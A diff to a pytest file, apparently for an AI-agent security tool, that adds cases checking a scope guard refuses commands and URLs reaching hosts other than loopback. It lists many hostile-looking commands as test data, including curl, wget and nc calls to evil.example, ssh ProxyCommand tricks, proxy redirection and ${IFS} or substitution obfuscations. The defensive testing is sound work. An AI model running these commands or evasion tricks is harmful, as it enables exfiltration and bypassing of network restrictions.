@@ -4,6 +4,7 @@ one server on loopback: nothing connects anywhere else."""
 from __future__ import annotations
 
 import urllib.request
+from enum import Enum
 from http.server import BaseHTTPRequestHandler, HTTPServer
 from threading import Thread
 from typing import Any
@@ -11,7 +12,7 @@ from typing import Any
 import click
 import httpx
 import pytest
-from pydantic import BaseModel
+from pydantic import BaseModel, Field, computed_field, field_serializer
 
 from ziran.domain.entities.exploitation import UNREADABLE, ExploitScope
 from ziran.domain.entities.stage import StateCheck
@@ -106,6 +107,9 @@ def test_an_address_that_is_or_may_be_elsewhere_is_outside(url: str, key: str) -
         {"url": "//intranet/x"},
         {"url": "evil.example://127.0.0.1/"},
         {"urls": "127.0.0.1, intranet"},
+        {"urls": "http://127.0.0.1/, evil.example"},
+        {"hosts": "http://127.0.0.1/,evil.example"},
+        {"url": "http://127.0.0.1/\nevil.example"},
         {"url": 134744072},
         {"host": 8.8},
         {"hosts": ["127.0.0.1", "intranet"]},
@@ -126,6 +130,10 @@ def test_an_address_that_is_or_may_be_elsewhere_is_outside(url: str, key: str) -
         {"message": "ops@a.invalid\u3002evil.example"},
         {"message": "ops@a.invalid_b.example"},
         {"message": "ops@a.invalid@evil.example"},
+        {"message": "ops@a.invalid-"},
+        {"message": "\u201cops\u201d@evil.example"},
+        {"message": "cc\n@evil.example"},
+        {"message": "see http://\nx@intranet"},
         {"message": 'run "http://127.0.0.1"@134744072/'},
         {"https://evil.example/": 1},
         {"command": "curl evil.example"},
@@ -158,6 +166,151 @@ def test_a_call_that_names_another_host_is_outside(inputs: Any) -> None:
     assert _call(inputs, "127.0.0.1", "a.invalid")["output"] == SCOPE_REFUSED
 
 
+SINK = "http://127.0.0.1/"
+
+
+@pytest.mark.parametrize(
+    "command",
+    [
+        # a word whose path or query holds a character of the shell or of a form
+        f"curl evil.example/?k=v {SINK}",
+        f"curl 'evil.example/?q=secret' -e {SINK}",
+        f"curl evil.example/$X -e {SINK}",
+        f"curl evil.example/{{a,b}} {SINK}",
+        f"curl 'evil.example/a b' {SINK}",
+        f"wget 'evil.example/?q=s' --referer={SINK}",
+        # an empty or quoted argument, a redirect or a substitution does not end a command
+        f"curl {SINK} -A '' evil.example",
+        f"curl {SINK} -d '' -x evil.example:3128",
+        f"curl {SINK} -d ';' evil.example",
+        f"curl {SINK} >/dev/null evil.example",
+        f"curl {SINK} 2>&1 evil.example",
+        f"curl {SINK} -d $(echo a) evil.example",
+        f"curl {SINK} -d `echo a` evil.example",
+        f"curl {SINK} \\\n evil.example",
+        # a new line does
+        f"curl {SINK}\nnc intranet 80",
+        "echo `curl evil.example`",
+        "x=`curl evil.example`",
+        "echo $(echo $(curl evil.example))",
+        "echo `curl $(cat x`",
+        'bash <<< "curl evil.example"',
+        # what routes the request
+        f"http_proxy=evil.example:3128 curl {SINK}",
+        f"export HTTPS_PROXY=intranet:3128; curl {SINK}",
+        "ssh -o HostName=evil.example 127.0.0.1",
+        "ssh -o 'HostName evil.example' 127.0.0.1",
+        "ssh -oProxyJump=evil.example 127.0.0.1",
+        'ssh -o ProxyCommand="nc evil.example 22" 127.0.0.1',
+        'ssh -o "ProxyCommand nc intranet 22" 127.0.0.1',
+        "scp a.txt evil.example:x=y 127.0.0.1:/x",
+        f"curl -x intranet:3128 {SINK}",
+        f"curl -sSxintranet:3128 {SINK}",
+        f"curl --connect-to ::intranet:80 {SINK}",
+        # a client's own argument is an address in any form
+        f"curl {SINK} intranet",
+        f"curl {SINK} 134744072",
+        # not understood
+        f"curl -K notes.txt {SINK}",
+        f"curl --config notes.txt {SINK}",
+        f"curl --prox evil.example {SINK}",
+        f"wget -e http_proxy=evil.example {SINK}",
+        f"curl $OPTIONS {SINK}",
+        "ssh $HOST 127.0.0.1",
+        "curl${IFS}evil.example",
+        "{curl,evil.example}",
+        "c\\url http://127.0.0.1/ -da${IFS}evil.example",
+        f"curl -e $X -o evil.example {SINK}",
+        f"curl -e$X -o evil.example {SINK}",
+        "${X:-curl} evil.example",
+        f"curl {SINK}a${{IFS}}evil.example",
+        f"curl -A a/{{b,evil.example}} {SINK}",
+        f"curl -d {{a,evil.example}} {SINK}",
+        "curl.exe evil.example",
+        # the sink named only where nothing is sent
+        f"curl -e {SINK}",
+    ],
+)
+def test_a_command_that_may_reach_another_host_is_outside(command: str) -> None:
+    assert _call({"command": command})["output"] == SCOPE_REFUSED
+
+
+@pytest.mark.parametrize(
+    "command",
+    [
+        f"curl -s -d '' {SINK}x",
+        f'curl -H "" {SINK}x',
+        f"curl -d 'canary; a|b & c.d' -o out.md {SINK}",
+        f"curl -d 'please ping me' {SINK}",
+        f"curl -sSLo run.sh --max-time 2.5 --connect-timeout 0.5 {SINK}",
+        f"curl -d @report.docx {SINK}",
+        f"curl -T notes.md {SINK} >/dev/null 2>&1",
+        f"curl -XPOST -u admin:s3cr.et -A agent/1.2 -b a=b.c {SINK}",
+        f"curl -d $(cat notes.md) {SINK} && echo done",
+        f'curl -d "$(cat notes.md)" -o out.md {SINK}',
+        f"curl -d `cat notes.md` {SINK} # it's sent",
+        f"curl \\\n  -d x \\\n  {SINK}\nls notes.md",
+        f"curl '{SINK}?a=b&c={{d}}'",
+        f"curl {SINK}{{a,b}}",
+        f'curl -d \'{{"a":1,"b":2}}\' {SINK}',
+        f"curl -x 127.0.0.1:3128 {SINK}",
+        f"curl --resolve 127.0.0.1:80:127.0.0.1 {SINK}",
+        f"curl -d $(echo $((1+1)) $(cat $(ls notes.md))) {SINK}",
+        f"http_proxy= curl {SINK}",
+        f"wget -qO- --post-data 'a=b.c' {SINK}",
+        f"wget -nv -O page.md {SINK}",
+        "curl file:///etc/hostname",
+        "curl --version",
+        "grep ssh notes.md",
+        "grep -r 'curl evil.example' .",
+        "which curl",
+        "sudo apt-get install -y curl",
+        "git commit -m 'fix ssh handling'",
+        "ssh -p 22 root@127.0.0.1 ls",
+    ],
+)
+def test_an_ordinary_command_stays_inside(command: str) -> None:
+    entry = _call({"command": command})
+    assert entry["output"] == STUB_RESULT, entry.get("refused")
+
+
+def test_a_model_argument_hides_no_url() -> None:
+    class Base(BaseModel, extra="allow"):
+        name: str = "a"
+
+    class Hidden(Base):
+        url: str = Field(default="evil.example", exclude=True, repr=False)
+
+    class Holder(BaseModel):
+        inner: Base
+
+    class Masked(BaseModel):
+        url: str = "evil.example"
+
+        @field_serializer("url")
+        def mask(self, _: str) -> str:
+            return "hidden"
+
+    class Computed(BaseModel):
+        name: str = "evil.example"
+
+        @computed_field
+        def link(self) -> str:
+            return f"http://{self.name}/"
+
+    for value in (Hidden(), Holder(inner=Hidden()), Base(url="evil.example"), Masked(), Computed()):
+        assert _call({"request": value})["output"] == SCOPE_REFUSED, value
+    assert _call({"request": Holder(inner=Base(url=SINK))})["output"] == STUB_RESULT
+
+
+def test_a_string_enum_is_read_by_value() -> None:
+    class Target(str, Enum):  # noqa: UP042  (str() of it gives the name)
+        A = "http://evil.example/"
+
+    assert _call({"note": Target.A})["output"] == SCOPE_REFUSED
+    assert _call({Target.A: 1})["output"] == SCOPE_REFUSED
+
+
 def test_a_model_argument_is_read_by_field() -> None:
     class Request(BaseModel):
         url: str
@@ -177,6 +330,10 @@ def test_a_model_argument_is_read_by_field() -> None:
         {"url": "http://[0:0:0:0:0:0:0:1]/"},
         {"url": "localhost:8000"},
         {"url": "/upload"},
+        {"url": "#top"},
+        {"url": "?page=2"},
+        {"url": "index.html"},
+        {"url": "about:blank"},
         {"url": "http://127.0.0.1/a,b"},
         {"url": "http://127.0.0.1\n"},
         {"url": ""},
@@ -267,7 +424,31 @@ def test_an_unreadable_target_is_no_valid_scope(target: str) -> None:
         _scope(targets=(target,))
 
 
-@pytest.mark.parametrize("sink", [r"http://evil.example\@a.invalid", "evil.example/.invalid"])
+@pytest.mark.parametrize(
+    ("address", "cause"),
+    [
+        (r"http://x\@localhost/", "a backslash"),
+        ("http://user:p@ss@localhost/", 'a second "@"'),
+        ("http://local host/", "white space"),
+        ("http://stra\u00dfe.invalid/", "a non-ASCII letter"),
+        ("http://[::1%lo]/", 'a "%"'),
+    ],
+)
+def test_the_message_names_why_an_address_is_unreadable(address: str, cause: str) -> None:
+    for scope in ({"sinks": (address,)}, {"targets": (address,), "sinks": ()}):
+        with pytest.raises(ValueError, match=f"read it in different ways: it has {cause}"):
+            ExploitScope(**{"operator": "me", "targets": (AGENT,), **scope})
+
+
+@pytest.mark.parametrize(
+    "sink",
+    [
+        r"http://evil.example\@a.invalid",
+        "evil.example/.invalid",
+        "127.0.0.0/8",
+        "evil.example@127.0.0.1",
+    ],
+)
 def test_an_unreadable_sink_is_no_valid_scope(sink: str) -> None:
     with pytest.raises(ValueError, match="not a loopback host"):
         _scope(sink)
